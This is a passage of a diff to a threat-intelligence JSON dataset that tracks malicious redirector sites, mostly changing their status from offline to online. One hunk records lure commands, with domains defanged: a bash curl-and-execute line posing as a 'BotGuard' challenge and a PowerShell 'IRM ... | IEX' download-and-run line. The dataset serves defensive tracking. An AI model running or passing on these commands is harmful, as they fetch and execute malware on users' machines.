    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://waldfriedhof-fuer-tiere.de/",
    "brand": null,
    "product": null,
@@ -316833,7 +316775,7 @@
    "hosts": [
     {
      "host": "waldfriedhof-fuer-tiere.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -319354,11 +319296,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://wer-design.de/",
    "brand": null,
    "product": null,
@@ -319387,7 +319329,7 @@
    "hosts": [
     {
      "host": "wer-design.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -321245,11 +321187,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://winkelgrund.de/",
    "brand": null,
    "product": null,
@@ -321278,7 +321220,7 @@
    "hosts": [
     {
      "host": "winkelgrund.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -322477,11 +322419,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-18",
    "last_seen": "2026-11-05",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://wr2.com.br/",
    "brand": null,
    "product": null,
@@ -322503,7 +322445,7 @@
    "hosts": [
     {
      "host": "wr2.com.br",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-18",
      "last_seen": "2026-11-05"
     }
@@ -324826,10 +324768,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '2uqv0mtr[.]argyllanimalaid[.]org[.]uk/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-[id]/-/raw/main/843b6d0c-c4ef-4e12-bc10-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'lbihc6oo[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-[id]/-/raw/main/211-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '2uqv0mtr[.]argyllanimalaid[.]org[.]uk/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "lbihc6oo.depereselect.org",
     "2uqv0mtr.argyllanimalaid.org.uk"
    ],
    "lure_from": []
@@ -325387,11 +325331,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://xn--coc-ingolstadt-sd-i3b.de/",
    "brand": null,
    "product": null,
@@ -325420,7 +325364,7 @@
    "hosts": [
     {
      "host": "xn--coc-ingolstadt-sd-i3b.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -325536,11 +325480,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-12-01",
    "last_seen": "2026-12-02",
-   "last_online": "2026-12-07",
-   "offline_since": "2026-12-08",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://xn--jrgen-gutknecht-zvb.de/",
    "brand": null,
    "product": null,
@@ -325569,7 +325513,7 @@
    "hosts": [
     {
      "host": "xn--jrgen-gutknecht-zvb.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-12-01",
      "last_seen": "2026-12-02"
     }
@@ -332834,11 +332778,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-30",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://zoek-je-hovenier.nl/nl/",
    "brand": null,
    "product": null,
@@ -332867,7 +332811,7 @@
    "hosts": [
     {
      "host": "zoek-je-hovenier.nl",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-30",
      "last_seen": "2026-10-31"
     }
